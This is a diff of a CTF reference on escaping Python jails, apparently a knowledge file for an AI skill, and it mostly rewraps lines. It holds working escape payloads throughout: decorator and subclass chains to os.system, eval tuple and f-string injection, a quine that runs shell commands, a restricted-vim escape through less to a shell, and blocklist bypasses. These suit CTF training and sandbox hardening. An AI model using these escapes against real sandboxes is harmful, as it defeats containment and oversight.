@@ -1,6 +1,9 @@
 # Preserved source: pyjails.md
 
-This reference is a debrandized preservation copy of imported CTF-skill material. It keeps technical techniques, code patterns, workflows, and decision cues while removing challenge, platform, and competition branding. Treat it as a domain knowledge bank loaded after the concise SKILL.md routing guidance.
+This reference is a debrandized preservation copy of imported CTF-skill
+material. It keeps technical techniques, code patterns, workflows, and decision
+cues while removing challenge, platform, and competition branding. Treat it as a
+domain knowledge bank loaded after the concise SKILL.md routing guidance.
 
 # CTF Misc - Python Jails
 
@@ -37,13 +40,18 @@ This reference is a debrandized preservation copy of imported CTF-skill material
 - [Restricted vim Escape via K (man) to:!sh]
 - [Python Name Mangling and Attribute Access]
 - [Decorator-Based Escape]
-  - [Technique 1: `function.__name__` as String Keys](#technique-1-function__name__-as-string-keys)
-  - [Technique 2: Name Extractor via getset_descriptor](#technique-2-name-extractor-via-getset_descriptor)
-  - [Technique 3: Accessing Real Builtins via \_\_loader\_\_](#technique-3-accessing-real-builtins-via-__loader__)
+  - [Technique 1: `function.__name__` as String
+    Keys](#technique-1-function__name__-as-string-keys)
+  - [Technique 2: Name Extractor via
+    getset_descriptor](#technique-2-name-extractor-via-getset_descriptor)
+  - [Technique 3: Accessing Real Builtins via
+    \_\_loader\_\_](#technique-3-accessing-real-builtins-via-__loader__)
   - [Full Exploit Chain](#full-exploit-chain)
-  - [How the Decorator Chain Works (Bottom-Up)](#how-the-decorator-chain-works-bottom-up)
+  - [How the Decorator Chain Works
+    (Bottom-Up)](#how-the-decorator-chain-works-bottom-up)
   - [Variations](#variations)
-  - [Constraints Checklist for This Technique](#constraints-checklist-for-this-technique)
+  - [Constraints Checklist for This
+    Technique](#constraints-checklist-for-this-technique)
   - [When \_\_loader\_\_ Is Not Available](#when-__loader__-is-not-available)
 - [Quine + Context Detection for Code Execution]
 - [Restricted Character Repunit Decomposition]
@@ -316,9 +324,13 @@ __Other dangerous vars:__
 
 ## Decorator-Based Escape
 
-__Pattern:__ `ast.Call` banned, no quotes, no `=`, no commas, charset `a-z0-9()[]:._@\n`. Exec context has `__builtins__={}` and `__loader__=_frozen_importlib.BuiltinImporter`.
+__Pattern:__ `ast.Call` banned, no quotes, no `=`, no commas, charset
+`a-z0-9()[]:._@\n`. Exec context has `__builtins__={}` and
+`__loader__=_frozen_importlib.BuiltinImporter`.
 
-__Key insight:__ Decorators bypass `ast.Call` — `@expr` on `def name(): body` compiles to `name = expr(func)`, calling `expr` without an `ast.Call` node. This also provides assignment without `=`.
+__Key insight:__ Decorators bypass `ast.Call` — `@expr` on `def name(): body`
+compiles to `name = expr(func)`, calling `expr` without an `ast.Call` node. This
+also provides assignment without `=`.
 
 ### Technique 1: `function.__name__` as String Keys
 
@@ -335,7 +347,8 @@ Use as dict subscript: `some_dict[exec.__name__]` accesses `some_dict["exec"]`.
 
 ### Technique 2: Name Extractor via getset_descriptor
 
-`function_type.__dict__['__name__'].__get__` takes a function and returns its `.__name__` string. This enables chained decorators:
+`function_type.__dict__['__name__'].__get__` takes a function and returns its
+`.__name__` string. This enables chained decorators:
 
 ```python
 @dict_obj.__getitem__        # Step 2: dict["key_name"] → value
@@ -351,7 +364,8 @@ def key_name():              # function with __name__ == "key_name"
 __loader__.load_module.__func__.__globals__["__builtins__"]
 ```
 
-Contains real `exec`, `__import__`, `print`, `compile`, `chr`, `type`, `getattr`, `setattr`, etc.
+Contains real `exec`, `__import__`, `print`, `compile`, `chr`, `type`,
+`getattr`, `setattr`, etc.
 
 ### Full Exploit Chain
 
@@ -399,11 +413,15 @@ Executes as: `name = outer_func(inner_func(function_named_name))`
 
 For the `__import__` extraction:
 
-1. `__builtins__.__class__` → `<class 'function'>` (type of our defined function)
-2. `.__dict__[__name__.__name__]` → `function.__dict__["__name__"]` → getset_descriptor
-3. `.__get__` → descriptor's getter (takes function, returns its `.__name__` string)
+1. `__builtins__.__class__` → `<class 'function'>` (type of our defined
+   function)
+2. `.__dict__[__name__.__name__]` → `function.__dict__["__name__"]` →
+   getset_descriptor
+3. `.__get__` → descriptor's getter (takes function, returns its `.__name__`
+   string)
 4. Applied to `def __import__(): 0` → returns string `"__import__"`
-5. `globals_dict["__builtins__"].__getitem__("__import__")` → real `__import__` function
+5. `globals_dict["__builtins__"].__getitem__("__import__")` → real `__import__`
+   function
 
 ### Variations
 
@@ -441,7 +459,8 @@ If `__loader__` isn't in scope but you have any function object `f`:
 
 - `f.__class__` → function type
 - `f.__globals__` → module globals where `f` was defined
-- `f.__globals__["__builtins__"]` → real builtins (if `f` is from a normal module)
+- `f.__globals__["__builtins__"]` → real builtins (if `f` is from a normal
+  module)
 
 If you have a class `C`:
 
@@ -451,7 +470,9 @@ If you have a class `C`:
 
 ## Quine + Context Detection for Code Execution
 
-__Pattern:__ Server asks for a quine (program that prints its own source code), validates it by running in a subprocess, then `exec()`s it in the main process with different globals.
+__Pattern:__ Server asks for a quine (program that prints its own source code),
+validates it by running in a subprocess, then `exec()`s it in the main process
+with different globals.
 
 __Exploit:__ Build a dual-purpose quine that:
 
@@ -463,15 +484,22 @@ __Exploit:__ Build a dual-purpose quine that:
 s='s=%r;print(s%%s,end="");__import__("os").system("cat /app/flag.txt")if"subprocess"in globals()else 0';print(s%s,end="");__import__("os").system("cat /app/flag.txt")if"subprocess"in globals()else 0
 ```
 
-__Key insight:__ `exec()` in the server process inherits the server's globals (imported modules like `subprocess`), while the subprocess validation has a clean environment. Use `"module_name" in globals()` or `"module_name" in dir()` as a gate to distinguish contexts. The quine structure `s='s=%r;...';print(s%s,end="")` is the classic Python quine pattern.
+__Key insight:__ `exec()` in the server process inherits the server's globals
+(imported modules like `subprocess`), while the subprocess validation has a
+clean environment. Use `"module_name" in globals()` or `"module_name" in dir()`
+as a gate to distinguish contexts. The quine structure
+`s='s=%r;...';print(s%s,end="")` is the classic Python quine pattern.
 
 -
 
 ## Restricted Character Repunit Decomposition
 
-__Pattern:__ Pick exactly 2 characters for your entire expression. Server evaluates `eval(long_to_bytes(eval(expr)))` — the outer eval runs the decoded Python code.
+__Pattern:__ Pick exactly 2 characters for your entire expression. Server
+evaluates `eval(long_to_bytes(eval(expr)))` — the outer eval runs the decoded
+Python code.
 
-__Strategy:__ Choose `1` and `+`. Decompose the target integer into a sum of repunits (111, 1111, 11111, etc.):
+__Strategy:__ Choose `1` and `+`. Decompose the target integer into a sum of
+repunits (111, 1111, 11111, etc.):
 
 ```python
 from Crypto.Util.number import bytes_to_long
@@ -494,15 +522,21 @@ expr = '+'.join(terms)  # e.g., "111...1+111...1+11+1+1"
 # len(expr) ≈ 2561 chars (fits 4096 limit)
 ```
 
-__Key insight:__ Any positive integer can be written as a sum of repunits (numbers like 1, 11, 111,...). The greedy algorithm produces ~O(log²(n)) terms. This converts a 2-character constraint into arbitrary code execution via `long_to_bytes()`. On the second unrestricted prompt, run `open('/flag.txt').read()`.
+__Key insight:__ Any positive integer can be written as a sum of repunits
+(numbers like 1, 11, 111,...). The greedy algorithm produces ~O(log²(n)) terms.
+This converts a 2-character constraint into arbitrary code execution via
+`long_to_bytes()`. On the second unrestricted prompt, run
+`open('/flag.txt').read()`.
 
-__Detection:__ Challenge restricts input character set to exactly 2 characters. Double-eval pattern (`eval(decode(eval(...)))`).
+__Detection:__ Challenge restricts input character set to exactly 2 characters.
+Double-eval pattern (`eval(decode(eval(...)))`).
 
 -
 
 ## Python eval() Jail Escape via Tuple Injection
 
-When the server does `eval("your." + input + "()")`, inject a tuple to execute arbitrary code:
+When the server does `eval("your." + input + "()")`, inject a tuple to execute
+arbitrary code:
 
 ```python
 # Server code: eval("your." + user_input + "()")
@@ -516,13 +550,22 @@ When the server does `eval("your." + input + "()")`, inject a tuple to execute a
 # eval("your.dig(),eval(name),exit()") -> executes payload from name
 ```
 
-__Key insight:__ Python `eval()` on a comma-separated expression creates a tuple, allowing multiple expressions to execute. `\x5f` hex escapes bypass underscore blacklists. When direct code injection is blocked, store payload in a variable (registration name, environment) and reference it via `eval(varname)` in the eval context. The general pattern: if the server wraps your input in `eval("prefix" + input + "suffix")`, use commas to break out of the intended expression and inject additional expressions as tuple elements.
+__Key insight:__ Python `eval()` on a comma-separated expression creates a
+tuple, allowing multiple expressions to execute. `\x5f` hex escapes bypass
+underscore blacklists. When direct code injection is blocked, store payload in a
+variable (registration name, environment) and reference it via `eval(varname)`
+in the eval context. The general pattern: if the server wraps your input in
+`eval("prefix" + input + "suffix")`, use commas to break out of the intended
+expression and inject additional expressions as tuple elements.
 
 -
 
 ## Python f-string Config Injection via Stored eval
 
-__Pattern:__ A config creator uses Python f-strings to render values. Store a payload as one config value, then reference it from another using eval(). Register key "a" with value `__import__("os").system("cat flag")`, then key "eval(a)" with value "{}".
+__Pattern:__ A config creator uses Python f-strings to render values. Store a
+payload as one config value, then reference it from another using eval().
+Register key "a" with value `__import__("os").system("cat flag")`, then key
+"eval(a)" with value "{}".
 
 ```python
 # Step 1: Store payload as config value
@@ -537,7 +580,10 @@ register_key("eval(a)", "{}")
 show_config()  # triggers f-string rendering -> RCE
 ```
 
-__Key insight:__ Python f-strings evaluate expressions in curly braces at render time. If config keys or values are rendered in f-strings, storing `eval(stored_key)` as a key name causes arbitrary code execution when the config is displayed. Two-step: store payload as value, reference via eval in key name.
+__Key insight:__ Python f-strings evaluate expressions in curly braces at render
+time. If config keys or values are rendered in f-strings, storing
+`eval(stored_key)` as a key name causes arbitrary code execution when the config
+is displayed. Two-step: store payload as value, reference via eval in key name.
 
 -
 
@@ -554,7 +600,8 @@ __Key insight:__ Python f-strings evaluate expressions in curly braces at render
 
 ## func_globals to Module Chain Traversal
 
-__Pattern:__ Access `os.system` through the `func_globals` dictionary of a loaded class's method, without importing any modules.
+__Pattern:__ Access `os.system` through the `func_globals` dictionary of a
+loaded class's method, without importing any modules.
 
 ```python
 # Step 1: Find catch_warnings in subclass list (commonly index 49 or 59)
@@ -573,13 +620,19 @@ g["linecache"].__dict__["os"].system("cat /flag.txt")
 ().__class__.__base__.__subclasses__()[59].__init__.__globals__["linecache"].__dict__["os"].system("id")
 ```
 
-__Key insight:__ The `warnings.catch_warnings` class is almost always loaded. Its `__init__.__globals__` contains a reference to `linecache`, which imports `os`. This chain avoids direct `import` statements. The subclass index varies by Python version — enumerate with `[(i,x.__name__) for i,x in enumerate(''.__class__.__mro__[1].__subclasses__())]`.
+__Key insight:__ The `warnings.catch_warnings` class is almost always loaded.
+Its `__init__.__globals__` contains a reference to `linecache`, which imports
+`os`. This chain avoids direct `import` statements. The subclass index varies by
+Python version — enumerate with `[(i,x.__name__) for i,x in
+enumerate(''.__class__.__mro__[1].__subclasses__())]`.
 
 -
 
 ## Restricted Charset Number Generation
 
-__Pattern:__ Generate arbitrary integers using only `~` (bitwise NOT), `<<` (left shift), `[]<[]` (False=0), and `{}<[]` (True=1) when numeric literals are forbidden.
+__Pattern:__ Generate arbitrary integers using only `~` (bitwise NOT), `<<`
+(left shift), `[]<[]` (False=0), and `{}<[]` (True=1) when numeric literals are
+forbidden.
 
 ```python
 def brainfuckize(nb):
@@ -595,7 +648,9 @@ def brainfuckize(nb):
 # Then use: "%c" % 65 → "A"
 ```
 
-__Key insight:__ Combine with `"%c" % ascii_value` to build arbitrary strings character by character. This bypasses jails that strip all alphanumeric characters while allowing operators and brackets.
+__Key insight:__ Combine with `"%c" % ascii_value` to build arbitrary strings
+character by character. This bypasses jails that strip all alphanumeric
+characters while allowing operators and brackets.
 
 -
 
@@ -603,14 +658,18 @@ __Key insight:__ Combine with `"%c" % ascii_value` to build arbitrary strings ch
 
 Three sandbox escape vectors that exploit Python's name visibility model.
 
-__1. Name mangling bypass:__ Python "private" `__method` names in a class are stored as `_ClassName__method`. They are accessible via `dir()` and `getattr()` — not truly private.
+__1. Name mangling bypass:__ Python "private" `__method` names in a class are
+stored as `_ClassName__method`. They are accessible via `dir()` and `getattr()`
+— not truly private.
 
 ```python
 # Name mangling bypass
 getattr(obj, dir(obj)[0])()  # calls _ClassName__method
 ```
 
-__2. Function constant leakage:__ All string literals inside a function body are stored in `func_code.co_consts` (Python 2) or `__code__.co_consts` (Python 3) and are readable from outside.
+__2. Function constant leakage:__ All string literals inside a function body are
+stored in `func_code.co_consts` (Python 2) or `__code__.co_consts` (Python 3)
+and are readable from outside.
 
 ```python
 # func_code local variable leak (Python 2)
@@ -620,7 +679,8 @@ func.func_code.co_consts  # reveals all string literals in function
 func.__code__.co_consts
 ```
 
-__3. Module docstring as data store:__ Module-level triple-quoted strings become `module.__doc__`, readable without needing file access.
+__3. Module docstring as data store:__ Module-level triple-quoted strings become
+`module.__doc__`, readable without needing file access.
 
 ```python
 # Module docstring access
@@ -628,13 +688,17 @@ import target_module
 target_module.__doc__  # reads module-level triple-quoted string
 ```
 
-__Key insight:__ Python `__` prefix is name-mangled, not truly private — `dir(obj)` + `getattr()` bypass it. `func_code.co_consts` exposes all literal constants defined inside a function. Module docstrings are always readable as `__doc__` without file access.
+__Key insight:__ Python `__` prefix is name-mangled, not truly private —
+`dir(obj)` + `getattr()` bypass it. `func_code.co_consts` exposes all literal
+constants defined inside a function. Module docstrings are always readable as
+`__doc__` without file access.
 
 -
 
 ## Multi-Stage Payload with Class Attribute Persistence
 
-__Pattern:__ Store intermediate code fragments across multiple jail submissions by writing to class attributes of subclasses.
+__Pattern:__ Store intermediate code fragments across multiple jail submissions
+by writing to class attributes of subclasses.
 
 ```python
 # Stage 1: Store code fragment on a subclass
@@ -644,20 +708,33 @@ __Pattern:__ Store intermediate code fragments across multiple jail submissions 
 exec(().__class__.__base__.__subclasses__()[-2].payload)
 ```
 
-__Key insight:__ Class attributes persist across separate `eval()`/`exec()` calls within the same process. If the jail limits input length but allows multiple submissions, split the payload across submissions using subclass attributes as storage. Use `IncrementalDecoder` or any persistent subclass as the storage target.
+__Key insight:__ Class attributes persist across separate `eval()`/`exec()`
+calls within the same process. If the jail limits input length but allows
+multiple submissions, split the payload across submissions using subclass
+attributes as storage. Use `IncrementalDecoder` or any persistent subclass as
+the storage target.
 
 -
 
 ## Restricted vim Escape via K (man) to:!sh
 
-__Pattern:__ Sandbox launches a locked-down `vim` with `:shell`/`:!` mapped out and a secure-mode profile. Command-mode escapes are blocked, but normal-mode `K` (look up keyword under cursor via `keywordprg`, default `man`) still works. `man` internally paginates via `less`, and `less` itself has a documented shell-escape: typing `!sh` from the pager spawns a shell with the user's real privileges.
+__Pattern:__ Sandbox launches a locked-down `vim` with `:shell`/`:!` mapped out
+and a secure-mode profile. Command-mode escapes are blocked, but normal-mode `K`
+(look up keyword under cursor via `keywordprg`, default `man`) still works.
+`man` internally paginates via `less`, and `less` itself has a documented
+shell-escape: typing `!sh` from the pager spawns a shell with the user's real
+privileges.
 
 __Exploit steps:__
 
-1. Open any file in the restricted vim (or create one inline with `vim -c 'new' -c 'put! =\"ls\"'`).
-2. In normal mode, place the cursor on any identifier and press `K`. vim runs `man <word>`.
-3. `man` pipes output to `less`. Inside `less`, press `!sh` and hit Enter — the pager fork/execs a real shell.
-4. Alternatively, once inside `less` type `v` to launch `$EDITOR`; if `EDITOR=vim` is unset the default editor still allows shell escape via `:!`.
+1. Open any file in the restricted vim (or create one inline with `vim -c 'new'
+   -c 'put! =\"ls\"'`).
+2. In normal mode, place the cursor on any identifier and press `K`. vim runs
+   `man <word>`.
+3. `man` pipes output to `less`. Inside `less`, press `!sh` and hit Enter — the
+   pager fork/execs a real shell.
+4. Alternatively, once inside `less` type `v` to launch `$EDITOR`; if
+   `EDITOR=vim` is unset the default editor still allows shell escape via `:!`.
 
 ```text
 vim file.txt        # restricted vim opens
@@ -666,15 +743,26 @@ K                   # runs `man ls` → pager `less`
 !sh                 # less shell-escape → real shell
 ```
 
-__Hardening signals to check first:__ `keywordprg` value (`:set keywordprg?`), `secure` mode, whether `shell` option has been cleared, and the `LESSSECURE=1` environment variable. `LESSSECURE=1` specifically disables `!`, `|`, `v`, and `s` inside `less` — its absence is a green light for this escape.
+__Hardening signals to check first:__ `keywordprg` value (`:set keywordprg?`),
+`secure` mode, whether `shell` option has been cleared, and the `LESSSECURE=1`
+environment variable. `LESSSECURE=1` specifically disables `!`, `|`, `v`, and
+`s` inside `less` — its absence is a green light for this escape.
 
-__Key insight:__ Restricted editors almost always leak via chained pagers and keyword lookups. Catalog every command that spawns a child process (`K`/`keywordprg`, `:grep`, `:make`, `gx` for URL open, `:Man`) before touching `:!`. If even one child process uses `less` or another escape-friendly pager without `LESSSECURE=1`, you have a shell.
+__Key insight:__ Restricted editors almost always leak via chained pagers and
+keyword lookups. Catalog every command that spawns a child process
+(`K`/`keywordprg`, `:grep`, `:make`, `gx` for URL open, `:Man`) before touching
+`:!`. If even one child process uses `less` or another escape-friendly pager
+without `LESSSECURE=1`, you have a shell.
 
 -
 
 ## dir() Attribute Lookup Escape Bypassing __class__ Blocklist
 
-__Pattern:__ A sandbox substring-filters literal strings `__class__`, `__bases__`, `__subclasses__`, `eval`, and `import`, but `dir(obj)` is allowed and returns the attribute names as strings. Use `dir([])` to look up forbidden attribute names by index, then chain `getattr` calls to reach `object.__subclasses__()` without ever typing the blocked literals.
+__Pattern:__ A sandbox substring-filters literal strings `__class__`,
+`__bases__`, `__subclasses__`, `eval`, and `import`, but `dir(obj)` is allowed
+and returns the attribute names as strings. Use `dir([])` to look up forbidden
+attribute names by index, then chain `getattr` calls to reach
+`object.__subclasses__()` without ever typing the blocked literals.
 
 ```python
 # Blacklist: "__class__", "__subclasses__", "eval", "import", "exec"
@@ -697,4 +785,10 @@ for klass in subs:
 klass(["/bin/sh", "-c", "cat flag"])
 ```
 
-__Key insight:__ `dir()` is a *data* function: it returns plain strings. A substring blocklist scanning the source never sees the blocked words because they are generated at runtime from attribute table bytes. Any Python jail that filters source text without AST walking is defeated by one layer of indirection — `dir`, `globals().get(key)`, or `vars(obj)[key]`. When auditing a jail, always ask: "does the filter see the literal or the *value*?". If it only sees the literal, `dir()` indexing is the shortest escape.
+__Key insight:__ `dir()` is a *data* function: it returns plain strings. A
+substring blocklist scanning the source never sees the blocked words because
+they are generated at runtime from attribute table bytes. Any Python jail that
+filters source text without AST walking is defeated by one layer of indirection
+— `dir`, `globals().get(key)`, or `vars(obj)[key]`. When auditing a jail, always
+ask: "does the filter see the literal or the *value*?". If it only sees the
+literal, `dir()` indexing is the shortest escape.
